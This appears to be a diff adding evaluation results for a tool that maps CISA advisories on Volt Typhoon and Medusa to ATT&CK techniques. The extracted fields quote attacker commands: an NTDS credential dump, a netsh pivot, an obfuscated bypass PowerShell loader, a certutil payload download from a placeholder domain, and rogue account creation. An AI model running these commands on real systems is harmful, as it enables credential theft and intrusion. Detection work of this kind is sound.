@@ -1,0 +1,256 @@
+{
+  "reports": {
+    "aa23-144a_volt_typhoon_lotl.pdf": {
+      "hits": [
+        "T1033",
+        "T1047",
+        "T1059.001",
+        "T1090",
+        "T1489",
+        "T1560.001"
+      ],
+      "missed": [
+        "T1003.002"
+      ],
+      "ok_extra": [
+        "T1021.002",
+        "T1082"
+      ],
+      "ignored": [],
+      "false_pos": [
+        "T1136.001"
+      ],
+      "found": [
+        {
+          "technique": "T1021.002",
+          "method": "program",
+          "command": "net use \\\\127.0.0.1\\IPC$ /y /d"
+        },
+        {
+          "technique": "T1033",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1047",
+          "method": "program",
+          "command": "wmic process call create \"cmd.exe /c mkdir C:\\windows\\Temp\\McAfee_Logs & ntdsutil \\\"ac i ntds\\\" ifm \\\"create full C:\\Windows\\Temp\\McAfee_Logs\\\""
+        },
+        {
+          "technique": "T1059.001",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1082",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1090",
+          "method": "program",
+          "command": "netsh interface portproxy add v4tov4 listenport=50100 listenaddress=0.0.0.0 connectport=1433 connectaddress=<rfc1918 internal ip address>\" where <rfc1918 intern"
+        },
+        {
+          "technique": "T1136.001",
+          "method": "program",
+          "command": "net user/group/use \uf0a7 netsh \uf0a7 nltest"
+        },
+        {
+          "technique": "T1489",
+          "method": "program",
+          "command": "net stop \\"
+        },
+        {
+          "technique": "T1560.001",
+          "method": "program",
+          "command": "rar.exe a \u2013{REDACTED} c:\\Windows\\temp\\{REDACTED} D:\\{REDACTED}\\"
+        }
+      ]
+    },
+    "aa24-038a_volt_typhoon_ci.pdf": {
+      "hits": [
+        "T1047",
+        "T1059.001"
+      ],
+      "missed": [],
+      "ok_extra": [
+        "T1003.001",
+        "T1033",
+        "T1059",
+        "T1082",
+        "T1090",
+        "T1105",
+        "T1112",
+        "T1113",
+        "T1218",
+        "T1560.001"
+      ],
+      "ignored": [],
+      "false_pos": [
+        "T1136.001"
+      ],
+      "found": [
+        {
+          "technique": "T1003.001",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1033",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1047",
+          "method": "program",
+          "command": "wmic process get name,processid   WMI command lists all running processes with"
+        },
+        {
+          "technique": "T1059",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1059.001",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1082",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1090",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1105",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1112",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1113",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1136.001",
+          "method": "program",
+          "command": "net user Lists all user accounts"
+        },
+        {
+          "technique": "T1218",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1560.001",
+          "method": "program",
+          "command": "rar.exe) [T1560.001]"
+        }
+      ]
+    },
+    "aa25-071a_medusa.pdf": {
+      "hits": [
+        "T1047",
+        "T1059.001",
+        "T1082",
+        "T1105",
+        "T1490"
+      ],
+      "missed": [
+        "T1112"
+      ],
+      "ok_extra": [
+        "T1003.001",
+        "T1021.002",
+        "T1489",
+        "T1529"
+      ],
+      "ignored": [],
+      "false_pos": [
+        "T1136.001",
+        "T1547.001",
+        "T1563.002"
+      ],
+      "found": [
+        {
+          "technique": "T1003.001",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1021.002",
+          "method": "program",
+          "command": "net use"
+        },
+        {
+          "technique": "T1047",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1059.001",
+          "method": "program",
+          "command": "powershell -nop -w hidden -noni -ep bypass &([scriptblock]::create(( \uf0a7 New-Object System.IO.StreamReader( \uf0a7 New-Object System.IO.Compression.GzipStream(( \uf0a7 New-"
+        },
+        {
+          "technique": "T1082",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1105",
+          "method": "program",
+          "command": "certutil -f urlcache https://<domain>/<remotefile>.css <localfile>.dll"
+        },
+        {
+          "technique": "T1136.001",
+          "method": "program",
+          "command": "net user /add default <password> /domain [T1136.002]"
+        },
+        {
+          "technique": "T1489",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1490",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1529",
+          "method": "attack_id",
+          "command": ""
+        },
+        {
+          "technique": "T1547.001",
+          "method": "program",
+          "command": "reg add HKLM\\System\\CurrentControlSet\\Control\\Lsa /v DisableRestrictedAdmin /t"
+        },
+        {
+          "technique": "T1563.002",
+          "method": "program",
+          "command": "mstsc.exe /v:{hostname/ip} /u:{user} /p:{pass}"
+        }
+      ]
+    }
+  },
+  "expected": 15,
+  "hits": 13,
+  "found_counted": 34,
+  "correct": 29,
+  "recall": 0.867,
+  "precision": 0.853,
+  "false_pos": 5,
+  "date": "2026-12-12T20:26:32"
+}
